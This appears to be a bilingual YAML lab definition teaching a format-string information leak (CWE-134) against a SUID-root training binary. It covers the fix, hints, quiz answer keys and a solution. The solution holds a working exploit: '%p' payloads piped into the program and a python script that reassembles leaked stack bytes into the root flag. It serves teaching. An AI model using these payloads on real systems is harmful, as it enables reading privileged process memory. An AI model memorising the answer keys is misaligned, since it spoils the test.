@@ -1,0 +1,344 @@
+id: bin02-format
+path: binary
+area: binary
+level: medio
+score: 6
+order: 2
+tags: [binary-exploitation, format-string, info-leak, pwn]
+guides: [linux-base, report, metodo]
+cwes: [134]
+title: {it: "BIN02 · Format string: far trapelare un segreto dallo stack", en: "BIN02 · Format string: leak a secret off the stack"}
+summary:
+  it: "Un programma C SUID root legge la flag di root in un buffer sullo stack, poi ristampa il tuo messaggio passandolo a `printf` COME stringa di formato. Dando conversioni `%p`/`%lx` fai 'camminare' printf sullo stack e i byte del segreto trapelano in esadecimale little-endian: li riassembli e recuperi la flag. Poi impari a correggere il difetto."
+  en: "A SUID-root C program reads the root flag into a stack buffer, then echoes your message by passing it to `printf` AS the format string. Feeding `%p`/`%lx` conversions makes printf 'walk' the stack and the secret's bytes leak out as little-endian hex: you reassemble them and recover the flag. Then you learn how to fix the flaw."
+lesson:
+  it: |
+    ## Cos'e' una "format string"
+    Funzioni come `printf`, `fprintf`, `sprintf`, `syslog` prendono una **stringa di formato** e, in base
+    alle **conversioni** che contiene (`%d`, `%s`, `%p`, `%x`, `%n`...), vanno a leggere altri **argomenti**.
+    Uso corretto:
+
+    ```c
+    printf("%s", nome);     // la stringa di formato e' COSTANTE; 'nome' e' solo un dato
+    ```
+
+    ## Il difetto: l'input dell'utente usato COME formato
+    Se invece il programma scrive:
+
+    ```c
+    printf(nome);           // SBAGLIATO: 'nome' e' input dell'utente, usato come FORMATO
+    ```
+
+    allora e' l'**utente** a decidere quante e quali conversioni ci sono. Ma gli argomenti corrispondenti
+    **non esistono**: `printf` non sa che non ci sono, e li va a prendere comunque dove, per convenzione di
+    chiamata, dovrebbero stare — prima in alcuni **registri**, poi **direttamente dallo stack**. E' la
+    **format string non controllata** (CWE-134 *Use of Externally-Controlled Format String*).
+
+    ## Cosa si puo' fare con questo bug
+    - **`%p` / `%x` / `%lx`**: stampano, parola per parola, la memoria dello stack -> **information leak**
+      (fuga di informazioni). Una fila di `%p` "cammina" sullo stack e dumpa i valori che trova.
+    - **`%s`**: tratta la parola letta come un **puntatore** e stampa la stringa a quell'indirizzo -> si
+      possono leggere zone di memoria arbitrarie (e spesso far crashare il programma).
+    - **`%n`**: *scrive* in memoria il numero di byte stampati finora -> nei casi peggiori porta
+      all'esecuzione di codice. Per questo `%n` e' la conversione piu' pericolosa.
+
+    ## Perche' lo stack "parla": la convenzione di chiamata x86-64
+    Su x86-64 (System V) i primi argomenti di una funzione viaggiano nei **registri**
+    (`rdi` = la stringa di formato, poi `rsi, rdx, rcx, r8, r9`), e dal **settimo** in poi **sullo stack**.
+    Quindi le prime conversioni variadiche pescano dai registri (spesso valori "sporchi"), e dalla sesta
+    in poi leggono lo **stack** del frame corrente: li' vivono le **variabili locali** di `main`, buffer
+    compresi. Se un segreto e' stato copiato in un buffer di stack, una fila di `%p` prima o poi lo
+    attraversa e ne stampa i byte.
+
+    ## L'obiettivo di questo lab
+    Il programma SUID, **prima** di parlare con te, ha gia' letto `/root/root.txt` in un buffer
+    `secret[64]` sullo stack (con `open`/`read`, niente shell). La flag e' nella memoria del processo ma
+    **non viene stampata**. Tu non puoi leggere `/root/root.txt` (e' `root:root 0600`). L'**unica** via e'
+    far trapelare quei byte con il bug della format string: una fila di `%p`/`%lx`, e poi riassemblare i
+    byte esadecimali in ASCII (ricordando che x86-64 e' **little-endian**: in ogni parola i byte sono
+    "al contrario"). Qui pero' il punto vero e' **perche'** `printf(input)` e' pericoloso e **come si
+    corregge** in una riga.
+  en: |
+    ## What a "format string" is
+    Functions like `printf`, `fprintf`, `sprintf`, `syslog` take a **format string** and, based on the
+    **conversions** it contains (`%d`, `%s`, `%p`, `%x`, `%n`...), go and read further **arguments**.
+    Correct use:
+
+    ```c
+    printf("%s", name);     // the format string is CONSTANT; 'name' is just data
+    ```
+
+    ## The flaw: user input used AS the format
+    If instead the program writes:
+
+    ```c
+    printf(name);           // WRONG: 'name' is user input, used as the FORMAT
+    ```
+
+    then it is the **user** who decides how many conversions there are and of which kind. But the matching
+    arguments **do not exist**: `printf` has no way to know that, so it fetches them anyway from where the
+    calling convention says they should be — first from some **registers**, then **directly off the stack**.
+    This is the **uncontrolled format string** (CWE-134 *Use of Externally-Controlled Format String*).
+
+    ## What this bug lets you do
+    - **`%p` / `%x` / `%lx`**: print stack memory, one word at a time -> **information leak**. A run of
+      `%p` "walks" the stack and dumps the values it finds.
+    - **`%s`**: treats the read word as a **pointer** and prints the string at that address -> arbitrary
+      memory reads (and often a crash).
+    - **`%n`**: *writes* to memory the number of bytes printed so far -> in the worst cases it leads to
+      code execution. That is why `%n` is the most dangerous conversion.
+
+    ## Why the stack "talks": the x86-64 calling convention
+    On x86-64 (System V) a function's first arguments travel in **registers**
+    (`rdi` = the format string, then `rsi, rdx, rcx, r8, r9`), and from the **seventh** on **on the stack**.
+    So the first variadic conversions pull from registers (often "dirty" values), and from the sixth on they
+    read the current frame's **stack**: that is where `main`'s **local variables** live, buffers included.
+    If a secret has been copied into a stack buffer, a run of `%p` will sooner or later cross it and print
+    its bytes.
+
+    ## The goal of this lab
+    The SUID program, **before** talking to you, has already read `/root/root.txt` into a stack buffer
+    `secret[64]` (with `open`/`read`, no shell). The flag is in the process's memory but is **never
+    printed**. You cannot read `/root/root.txt` (it is `root:root 0600`). The **only** way is to leak those
+    bytes through the format-string bug: a run of `%p`/`%lx`, then reassemble the hex bytes into ASCII
+    (remembering x86-64 is **little-endian**: within each word the bytes are "reversed"). The real point
+    here, though, is **why** `printf(input)` is dangerous and **how to fix it** in one line.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo laboratorio della *Ditta Morandi*, **10.66.81.10**,
+    con le credenziali **utente / utente**.
+
+    Sul sistema c'e' un programma didattico SUID root: **`/usr/local/bin/vuln`** (sorgenti in
+    `/usr/local/src/vuln.c`). Legge un tuo messaggio e te lo **ristampa**. Girando come root, pero',
+    all'avvio ha gia' letto in memoria un segreto che non mostra mai.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. verifica che **non** puoi leggere direttamente `/root/root.txt` (e' di root, `0600`);
+    3. sfrutta la **format string non controllata** di `vuln` per far **trapelare dallo stack** i byte del
+       segreto (la flag di root), riassemblali e recupera la flag;
+    4. annota **la classe di vulnerabilita'**, **la chiamata pericolosa** e **la conversione** che hai
+       usato per leggere lo stack.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s lab node, **10.66.81.10**, with the credentials
+    **utente / utente**.
+
+    On the system there is a SUID-root training program: **`/usr/local/bin/vuln`** (source in
+    `/usr/local/src/vuln.c`). It reads a message of yours and **echoes it back**. Running as root, though,
+    at start it has already read into memory a secret it never shows.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. confirm you **cannot** read `/root/root.txt` directly (it is root-owned, `0600`);
+    3. exploit `vuln`'s **uncontrolled format string** to **leak off the stack** the secret's bytes (the
+       root flag), reassemble them and recover the flag;
+    4. note **the vulnerability class**, **the dangerous call** and **the conversion** you used to read the
+       stack.
+networks:
+  - {name: lan, subnet: 10.66.81.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.81.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root via format-string leak", en: "Root via format-string leak"}, points: 40, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: classe, points: 5, prompt: {it: "Qual e' la classe di vulnerabilita' sfruttata?", en: "What is the class of vulnerability exploited?"}, answers: ["format string", "uncontrolled format string", "format string bug", "%n", "re:(?i)format.?string|format.?specifier|%n|uncontrolled.?format"]}
+  - {id: chiamata, points: 5, prompt: {it: "Quale chiamata di libreria, usando il tuo input come formato, e' il difetto?", en: "Which library call, using your input as the format, is the flaw?"}, answers: ["printf", "printf(buf)", "re:(?i)printf"]}
+  - {id: conversione, points: 5, prompt: {it: "Quale conversione hai usato per far trapelare la memoria dello stack?", en: "Which conversion did you use to leak stack memory?"}, answers: ["%p", "%x", "%lx", "%s", "re:(?i)%p|%x|%lx|%s"]}
+hints:
+  - {cost: 2, text: {it: "Il programma stampa il TUO input COME stringa di formato (`printf(buf)`), non come semplice testo. Prova a dargli in pasto qualche conversione invece di parole normali: scrivi `%p %p %p %p` e guarda cosa compare. Non sono i tuoi caratteri: sono valori presi dalla memoria.", en: "The program prints YOUR input AS the format string (`printf(buf)`), not as plain text. Try feeding it a few conversions instead of normal words: type `%p %p %p %p` and watch what comes out. Those are not your characters: they are values pulled from memory."}}
+  - {cost: 4, text: {it: "Una fila di `%p` (oppure `%lx`) 'cammina' sullo stack e stampa parola per parola la memoria del frame. Dai in pasto MOLTE conversioni in un colpo solo (decine), cosi' da attraversare anche il buffer dove gira il segreto. Non interattivo: `python3 -c \"import sys; sys.stdout.write('%p.'*60)\" | /usr/local/bin/vuln`.", en: "A run of `%p` (or `%lx`) 'walks' the stack and prints the frame's memory word by word. Feed MANY conversions at once (dozens), so you also cross the buffer that holds the secret. Non-interactive: `python3 -c \"import sys; sys.stdout.write('%p.'*60)\" | /usr/local/bin/vuln`."}}
+  - {cost: 6, text: {it: "La flag e' sparsa su parole consecutive dello stack, ma x86-64 e' LITTLE-ENDIAN: in ogni parola i byte sono al contrario. Non cercarli a occhio: impacchetta ogni valore con `struct.pack('<Q', v)` e concatena, poi i byte ASCII della flag appaiono nel giusto ordine. Dumpa tante parole (60-80) e cerca il token nel risultato decodificato.", en: "The flag is spread over consecutive stack words, but x86-64 is LITTLE-ENDIAN: within each word the bytes are reversed. Don't eyeball them: pack each value with `struct.pack('<Q', v)` and concatenate, then the flag's ASCII bytes appear in the right order. Dump many words (60-80) and search the decoded result for the token."}}
+solution:
+  it: |
+    ## Il punto della lezione: come si CORREGGE (leggi prima questo)
+    Il difetto e' una sola riga: `printf(buf)`, dove `buf` e' input dell'utente usato **come stringa di
+    formato**. La correzione e' altrettanto breve e va imparata prima dell'exploit:
+
+    - **Usa SEMPRE una stringa di formato COSTANTE.** Il dato va passato come argomento, mai come formato:
+      ```c
+      printf("%s", buf);     // corretto
+      fputs(buf, stdout);    // ancora meglio se devi solo ristampare: niente conversioni, punto.
+      puts(buf);             // idem, aggiunge il newline
+      ```
+    - **Fai aiutare il compilatore.** Con `-Wformat -Wformat-security` (meglio con `-Werror=format-security`)
+      gcc/clang segnalano proprio `printf(buf)`: "format not a string literal and no format arguments".
+      Compila con quei flag in CI e il bug non passa la build.
+    - **`%n` non serve quasi mai:** glibc permette di disabilitarlo nei formati in memoria scrivibile
+      (`_FORTIFY_SOURCE`) e molti ambienti lo bloccano. Non fare affidamento su questo come difesa
+      primaria: la difesa primaria e' **non passare input come formato**.
+    - **Non tenere segreti in un processo che ristampa formati controllati dall'utente.** Se un dato
+      sensibile non deve trapelare, non deve stare nella memoria di un processo che l'utente puo' far
+      "parlare". E **lascia cadere i privilegi**: questo tool non ha motivo di girare SUID root
+      (`chmod u-s`) ne' di tenere in RAM una flag di soli root.
+
+    In sintesi, questa riga sola chiude il lab:
+    ```c
+    fputs(buf, stdout);   // oppure printf("%s", buf);
+    ```
+
+    ---
+
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.81.10          # password: utente
+    cat ~/user.txt                  # flag utente (leggibile direttamente)
+    cat ~/LEGGIMI.txt               # accenna a /usr/local/bin/vuln e ai sorgenti
+    id                              # utente normale: niente sudo, niente gruppi speciali
+    cat /root/root.txt              # "Permission denied": NON e' leggibile (root:root 0600)
+    ```
+
+    ## 2. Ricognizione del binario
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> bit SUID (la 's'), proprietario root: gira come root
+    cat /usr/local/src/vuln.c
+    ```
+    Nei sorgenti si vedono due cose: (a) all'avvio il programma apre e legge `/root/root.txt` in un buffer
+    locale `char secret[64]` (con `open`/`read`, **niente shell**) — la flag di root entra nella memoria
+    del processo ma non viene stampata; (b) poi legge una riga con `fgets` (lettura **limitata**: l'input
+    in se' non e' il bug) e la passa a **`printf(buf)`** — l'input usato **come formato**. Quello e' il
+    difetto.
+
+    ## 3. Confermare il bug
+    Prima prova con testo normale, poi con conversioni:
+    ```
+    echo 'ciao'      | /usr/local/bin/vuln     # ristampa "ciao" (innocuo)
+    echo '%p %p %p %p' | /usr/local/bin/vuln   # stampa valori esadecimali: NON sono i tuoi caratteri!
+    ```
+    Se `%p` produce indirizzi/valori, `printf` sta interpretando il tuo input come formato: **format string
+    non controllata** confermata.
+
+    ## 4. Dumpare lo stack e trovare il segreto
+    Una fila di `%p` (o `%lx`) "cammina" sullo stack. Dumpane **tante** parole (60-80), cosi' da
+    attraversare anche `secret[64]`:
+    ```
+    python3 -c "import sys; sys.stdout.write('%p.'*80 + '\n')" | /usr/local/bin/vuln
+    ```
+    Vedrai una lunga fila di valori: i primi sono registri/variabili varie, poi compaiono parole il cui
+    esadecimale, letto **al contrario** (little-endian), e' ASCII stampabile. Quelle sono i byte della flag.
+    (Nel binario fornito il segreto comincia intorno alla ~40ª conversione, ma NON fidarti dell'offset
+    esatto: cambia con compilatore/versione. Meglio dumpare molte parole e **cercare** il token.)
+
+    ## 5. Riassemblare la flag (little-endian) con python3
+    Non leggere i byte a occhio: lascia fare a `struct`. Impacchetta ogni parola in little-endian, concatena,
+    e cerca il token della flag nel risultato:
+    ```
+    python3 -c "import sys; sys.stdout.write('%p.'*80 + '\n')" | /usr/local/bin/vuln | python3 -c '
+    import sys, re, struct
+    data = sys.stdin.read()
+    words = re.findall(r"0x[0-9a-fA-F]+|\(nil\)", data)   # i %p di glibc: 0x... oppure (nil)
+    raw = b"".join(struct.pack("<Q", 0 if w=="(nil)" else int(w,16)) for w in words)
+    # i byte della flag ora sono nel giusto ordine. Elenchiamo i blocchi stampabili,
+    # scartando l eco del payload (i nostri stessi %p finiscono sullo stack come buffer):
+    for r in re.findall(rb"[ -~]{4,}", raw):
+        if b"%" not in r:            # il payload e fatto di %p: cosi resta solo la flag
+            sys.stdout.write("candidato: " + r.decode() + "\n")
+    '
+    ```
+    Fra i candidati stampati, quello che non e' il tuo payload e' la flag di root (il buffer con i tuoi
+    `%p` finisce anch'esso sullo stack: lo scartiamo perche' contiene `%`). Se usi `%lx` invece di `%p`,
+    cambia solo la regex delle parole: `re.findall(r"[0-9a-f]+", data)` e salta la gestione di `(nil)`.
+
+    ## 6. Perche' ha funzionato
+    `printf(buf)` ha trovato nel tuo input decine di `%p` ma **zero** argomenti: li ha letti comunque dallo
+    stack, dove `secret[64]` conteneva la flag che il processo (euid=root) aveva caricato all'avvio. Il bug
+    non ti ha dato una shell di root, ma ti ha fatto **leggere la memoria** di un processo privilegiato: un
+    **information leak** che espone un segreto a cui l'utente non avrebbe mai dovuto arrivare. La difesa e'
+    quella del primo paragrafo: mai passare input dell'utente come stringa di formato.
+  en: |
+    ## The point of the lesson: how to FIX it (read this first)
+    The flaw is a single line: `printf(buf)`, where `buf` is user input used **as the format string**. The
+    fix is just as short and should be learned before the exploit:
+
+    - **ALWAYS use a CONSTANT format string.** Data goes in as an argument, never as the format:
+      ```c
+      printf("%s", buf);     // correct
+      fputs(buf, stdout);    // even better if you only need to echo: no conversions, period.
+      puts(buf);             // same, adds the newline
+      ```
+    - **Let the compiler help.** With `-Wformat -Wformat-security` (better `-Werror=format-security`)
+      gcc/clang flag exactly `printf(buf)`: "format not a string literal and no format arguments". Build
+      with those flags in CI and the bug never passes the build.
+    - **`%n` is almost never needed:** glibc can disable it for formats in writable memory
+      (`_FORTIFY_SOURCE`) and many environments block it. Do not rely on that as the primary defense: the
+      primary defense is **not passing input as the format**.
+    - **Don't hold secrets in a process that echoes user-controlled formats.** If a sensitive value must
+      not leak, it must not live in the memory of a process the user can make "talk". And **drop
+      privileges**: this tool has no reason to run SUID root (`chmod u-s`) nor to keep a root-only flag in
+      RAM.
+
+    In short, this one line closes the lab:
+    ```c
+    fputs(buf, stdout);   // or printf("%s", buf);
+    ```
+
+    ---
+
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.81.10          # password: utente
+    cat ~/user.txt                  # user flag (directly readable)
+    cat ~/LEGGIMI.txt               # mentions /usr/local/bin/vuln and the source
+    id                              # a normal user: no sudo, no special groups
+    cat /root/root.txt              # "Permission denied": NOT readable (root:root 0600)
+    ```
+
+    ## 2. Binary recon
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> SUID bit (the 's'), owner root: it runs as root
+    cat /usr/local/src/vuln.c
+    ```
+    The source shows two things: (a) at start the program opens and reads `/root/root.txt` into a local
+    buffer `char secret[64]` (with `open`/`read`, **no shell**) — the root flag enters the process's memory
+    but is never printed; (b) then it reads a line with `fgets` (**bounded** input: the input itself is not
+    the bug) and passes it to **`printf(buf)`** — the input used **as the format**. That is the flaw.
+
+    ## 3. Confirm the bug
+    Try plain text first, then conversions:
+    ```
+    echo 'hello'     | /usr/local/bin/vuln     # echoes "hello" (harmless)
+    echo '%p %p %p %p' | /usr/local/bin/vuln   # prints hex values: those are NOT your characters!
+    ```
+    If `%p` produces addresses/values, `printf` is interpreting your input as the format: **uncontrolled
+    format string** confirmed.
+
+    ## 4. Dump the stack and find the secret
+    A run of `%p` (or `%lx`) "walks" the stack. Dump **many** words (60-80), so you also cross `secret[64]`:
+    ```
+    python3 -c "import sys; sys.stdout.write('%p.'*80 + '\n')" | /usr/local/bin/vuln
+    ```
+    You'll see a long row of values: the first ones are registers/various variables, then words appear whose
+    hex, read **backwards** (little-endian), is printable ASCII. Those are the flag's bytes. (In the shipped
+    binary the secret starts around the ~40th conversion, but do NOT trust the exact offset: it changes with
+    compiler/version. Better dump many words and **search** for the token.)
+
+    ## 5. Reassemble the flag (little-endian) with python3
+    Don't read the bytes by eye: let `struct` do it. Pack each word little-endian, concatenate, and search
+    for the flag token in the result:
+    ```
+    python3 -c "import sys; sys.stdout.write('%p.'*80 + '\n')" | /usr/local/bin/vuln | python3 -c '
+    import sys, re, struct
+    data = sys.stdin.read()
+    words = re.findall(r"0x[0-9a-fA-F]+|\(nil\)", data)   # glibc %p: 0x... or (nil)
+    raw = b"".join(struct.pack("<Q", 0 if w=="(nil)" else int(w,16)) for w in words)
+    # the flag bytes are now in the right order. List the printable runs, dropping the
+    # payload echo (our own %p end up on the stack as a buffer and show up too):
+    for r in re.findall(rb"[ -~]{4,}", raw):
+        if b"%" not in r:            # the payload is made of %p: this leaves only the flag
+            sys.stdout.write("candidate: " + r.decode() + "\n")
+    '
+    ```
+    Among the printed candidates, the one that is not your payload is the root flag (the buffer holding your
+    `%p` also ends up on the stack: we drop it because it contains `%`). If you use `%lx` instead of `%p`,
+    change only the word regex: `re.findall(r"[0-9a-f]+", data)` and drop the `(nil)` handling.
+
+    ## 6. Why it worked
+    `printf(buf)` found dozens of `%p` in your input but **zero** arguments: it read them off the stack
+    anyway, where `secret[64]` held the flag the process (euid=root) had loaded at start. The bug did not
+    give you a root shell, but it let you **read the memory** of a privileged process: an **information
+    leak** exposing a secret the user should never have reached. The defense is the one in the first
+    paragraph: never pass user input as a format string.
